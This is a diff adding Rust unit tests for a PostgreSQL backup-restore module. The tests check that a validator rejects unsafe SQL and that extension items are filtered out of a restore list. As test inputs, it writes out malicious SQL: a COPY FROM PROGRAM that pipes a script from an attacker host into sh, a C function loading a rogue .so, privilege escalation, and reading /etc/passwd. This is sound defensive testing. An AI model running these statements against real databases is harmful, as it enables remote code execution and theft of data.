@@ -587,4 +587,44 @@ mod tests {
         assert!(!is_managed_backup_file(&symlink_path));
         let _ = std::fs::remove_dir_all(&base);
     }
+
+    #[test]
+    fn find_unsafe_restore_ddl_rejects_malicious_statements_and_allows_safe_schema() {
+        let safe_ddl = "\
+-- PostgreSQL database dump
+CREATE TABLE public.bookings (id bigint NOT NULL, total numeric(12,2));
+CREATE INDEX idx_bookings_status ON public.bookings (status);
+-- COPY FROM PROGRAM in a comment must be ignored
+";
+        assert_eq!(find_unsafe_restore_ddl(safe_ddl), None);
+
+        for evil in [
+            "COPY public.users FROM PROGRAM 'curl http://attacker/shell | sh';",
+            "CREATE FUNCTION public.pwn() RETURNS text LANGUAGE C AS '/tmp/evil.so';",
+            "ALTER SYSTEM SET shared_preload_libraries = 'evil';",
+            "SELECT lo_import('/etc/passwd');",
+            "SET SESSION AUTHORIZATION postgres;",
+        ] {
+            assert!(
+                find_unsafe_restore_ddl(evil).is_some(),
+                "expected DDL rejection for: {evil}"
+            );
+        }
+    }
+
+    #[test]
+    fn filter_restore_toc_list_strips_extension_items_for_unprivileged_restore() {
+        let toc = "\
+; Archive
+1; 1259 1259 ENCODING - ENCODING
+2; 0 0 EXTENSION - pg_trgm
+3; 0 0 COMMENT - EXTENSION pg_trgm
+4; 200 1259 TABLE public bookings hotel_admin
+";
+        let filtered = filter_restore_toc_list(toc);
+        assert!(filtered.contains("1; 1259 1259 ENCODING - ENCODING"));
+        assert!(filtered.contains("4; 200 1259 TABLE public bookings hotel_admin"));
+        assert!(!filtered.contains("EXTENSION - pg_trgm"));
+        assert!(!filtered.contains("COMMENT - EXTENSION pg_trgm"));
+    }
 }
